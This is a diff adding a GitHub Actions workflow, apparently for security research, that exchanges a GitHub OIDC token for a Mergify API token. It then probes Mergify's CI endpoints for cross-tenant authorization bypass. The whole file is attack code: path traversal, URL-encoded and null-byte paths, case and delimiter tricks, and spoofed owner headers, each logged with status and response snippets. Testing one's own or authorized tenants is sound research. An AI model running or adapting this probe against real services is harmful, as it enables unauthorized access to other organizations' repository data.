@@ -1,0 +1,45 @@
+name: oidc-scope-bypass
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/github-script@v7
+        with:
+          script: |
+            const API='https://api.mergify.com/v1';
+            const tok = await core.getIDToken('https://api.mergify.com');
+            const ex = await fetch(`${API}/ci/oidc/exchange`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({id_token:tok})});
+            const mt = JSON.parse(await ex.text()).token;
+            const H={'Authorization':`Bearer ${mt}`};
+            const A='aryan-mrrobot/mergify-sectest-a';
+            const B='mergify-sectest-org-b/victim-repo';
+            // ci_reporting:write IS granted -> use an endpoint the token may call, vary the repo
+            const ep = (r)=>`${API}/ci/${r.split('/')[0]}/repositories/${r.split('/')[1]}/known-tests`;
+            const cases = [
+              ['baseline-own-B',            ep(B)],
+              ['xtenant-A-plain',           ep(A)],
+              ['xtenant-A-UPPERCASE',       `${API}/ci/ARYAN-MRROBOT/repositories/MERGIFY-SECTEST-A/known-tests`],
+              ['xtenant-A-urlencoded',      `${API}/ci/aryan%2Dmrrobot/repositories/mergify%2Dsectest%2Da/known-tests`],
+              ['traversal-from-B-to-A',     `${API}/ci/mergify-sectest-org-b/repositories/victim-repo/../../aryan-mrrobot/repositories/mergify-sectest-a/known-tests`],
+              ['dotdot-encoded',            `${API}/ci/mergify-sectest-org-b/repositories/victim-repo%2F..%2F..%2Faryan-mrrobot%2Frepositories%2Fmergify-sectest-a/known-tests`],
+              ['double-slash',              `${API}/ci//aryan-mrrobot/repositories/mergify-sectest-a/known-tests`],
+              ['trailing-dot',              `${API}/ci/aryan-mrrobot./repositories/mergify-sectest-a/known-tests`],
+              ['semicolon-suffix',          `${API}/ci/mergify-sectest-org-b;aryan-mrrobot/repositories/victim-repo;mergify-sectest-a/known-tests`],
+              ['null-byte',                 `${API}/ci/aryan-mrrobot%00/repositories/mergify-sectest-a/known-tests`],
+            ];
+            for (const [n,u] of cases) {
+              try {
+                const r = await fetch(u,{headers:H});
+                const b=(await r.text()).slice(0,95).replace(/\s+/g,' ');
+                console.log(`BP ${n} -> HTTP ${r.status} :: ${b}`);
+              } catch(e){ console.log(`BP ${n} -> ERR ${e.message}`); }
+            }
+            // header-based owner override attempts on an allowed endpoint
+            for (const h of [{'X-Mergify-Owner':'aryan-mrrobot'},{'X-Forwarded-Owner':'aryan-mrrobot'},{'Mergify-Repository':A}]) {
+              const r = await fetch(ep(A),{headers:{...H,...h}});
+              console.log(`BP hdr ${JSON.stringify(h)} -> HTTP ${r.status}`);
+            }
